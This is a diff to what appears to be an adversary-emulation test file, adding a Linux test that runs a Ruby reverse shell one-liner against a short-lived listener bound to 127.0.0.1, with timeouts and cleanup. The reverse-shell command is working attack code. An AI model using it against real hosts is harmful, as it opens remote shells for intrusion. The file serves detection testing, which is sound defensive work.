@@ -297,3 +297,34 @@ atomic_tests:
     command: sudo emacs -Q -nw --eval '(term "/bin/sh &")'
     name: sh
     elevation_required: true
+- name: Ruby Reverse Shell To A Local Listener
+  auto_generated_guid: 978328c8-61af-4e98-8f81-6adb6dac183d
+  description: |
+    Starts a short-lived listener on the loopback interface with Ruby, then connects back to it with the classic Ruby reverse shell one-liner
+    ("ruby -rsocket -e 'c=TCPSocket.open(...);exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c'"). The listener sends the command "id" followed by "exit" to
+    the shell and prints the output, then everything terminates by itself. All traffic stays on 127.0.0.1.
+    The listener binds an OS-assigned ephemeral port (port 0) and passes it to the client through a private temporary file, so no fixed port can be
+    claimed by another local process before the shell connects.
+  supported_platforms:
+  - linux
+  dependency_executor_name: sh
+  dependencies:
+  - description: |
+      ruby must be installed
+    prereq_command: |
+      command -v ruby >/dev/null
+    get_prereq_command: |
+      (apt-get install -y ruby || dnf install -y ruby || yum install -y ruby || zypper --non-interactive install ruby || apk add ruby) 2>/dev/null
+  executor:
+    name: sh
+    elevation_required: false
+    command: |
+      portfile="$(mktemp)"
+      timeout 15 ruby -rsocket -e 's=TCPServer.new("127.0.0.1",0);File.write(ARGV[0],s.addr[1].to_s);c=s.accept;c.puts "id";c.puts "exit";puts c.read' "$portfile" &
+      sleep 2
+      timeout 10 ruby -rsocket -e 'c=TCPSocket.open("127.0.0.1",File.read(ARGV[0]).to_i);exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c' "$portfile"
+      wait
+      rm -f "$portfile"
+    cleanup_command: |
+      # The listener and the shell end by themselves (bounded by timeout) and the port file is removed by the command
+      true
